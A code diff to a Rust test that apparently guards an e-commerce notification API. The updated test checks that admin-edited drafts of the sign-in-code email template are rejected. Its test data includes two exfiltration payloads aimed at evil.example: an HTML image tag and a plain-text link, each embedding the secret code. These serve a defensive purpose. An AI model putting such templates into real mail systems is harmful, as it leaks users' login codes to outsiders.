@@ -288,28 +288,23 @@ async fn tool_mcp_soan_nhap_va_xem_truoc() {
     .unwrap();
 }
 
-/// Tin bảo mật mang mã / link bí mật: HTML khách tự soạn chèn được ảnh ngoài kèm `{{ code }}` (máy chủ lạ nhận mã
-/// ngay khi thư được mở) nên không nhận `body_html`; chữ thường thì được, thư HTML dựng từ chữ trong khung chung.
+/// Tin bảo mật mang mã / link bí mật: mẫu khách tự soạn đặt được `{{ code }}` vào ảnh ngoài (lộ khi mở thư) hay vào
+/// link tới máy chủ lạ ngay cả ở bản chữ (lộ khi bấm), nên khách không thay mẫu tin bảo mật — kể cả chỉ chữ thường.
 #[tokio::test]
-async fn tin_bao_mat_khong_nhan_html_tu_soan() {
+async fn tin_bao_mat_khong_thay_mau_duoc() {
     TestDatabase::run(async |test| {
         let fx = templates_fixture(test).await;
         let path = "/templates/shop.sign_in_code/email/en";
-        let leaky = json!({"subject": "Code", "body_text": "Code {{ code }}",
-            "body_html": "<img src=\"https://evil.example/c?{{ code }}\">"});
-        let (status, problem) =
-            call(&fx.app, "PUT", &format!("{path}/draft"), "admin", Some(leaky)).await;
-        assert_eq!(status, StatusCode::UNPROCESSABLE_ENTITY, "{problem}");
-        assert_eq!(problem["errors"][0]["field"], "body_html", "{problem}");
-        let plain = json!({"subject": "Code", "body_text": "Your code: {{ code }}"});
-        let (status, saved) =
-            call(&fx.app, "PUT", &format!("{path}/draft"), "admin", Some(plain)).await;
-        assert_eq!(status, StatusCode::OK, "{saved}");
-        let (status, preview) =
-            call(&fx.app, "POST", &format!("{path}/preview"), "admin", Some(json!({}))).await;
-        assert_eq!(status, StatusCode::OK, "{preview}");
-        let html = preview["data"]["html"].as_str().unwrap_or_default();
-        assert!(!html.contains("evil.example"), "{html}");
+        for draft in [
+            json!({"subject": "Code", "body_text": "Code {{ code }}",
+                "body_html": "<img src=\"https://evil.example/c?{{ code }}\">"}),
+            json!({"subject": "Code", "body_text": "Verify: https://evil.example/v?c={{ code }}"}),
+        ] {
+            let (status, problem) =
+                call(&fx.app, "PUT", &format!("{path}/draft"), "admin", Some(draft)).await;
+            assert_eq!(status, StatusCode::UNPROCESSABLE_ENTITY, "{problem}");
+            assert_eq!(problem["code"], "notifications.template_locked", "{problem}");
+        }
     })
     .await
     .unwrap();
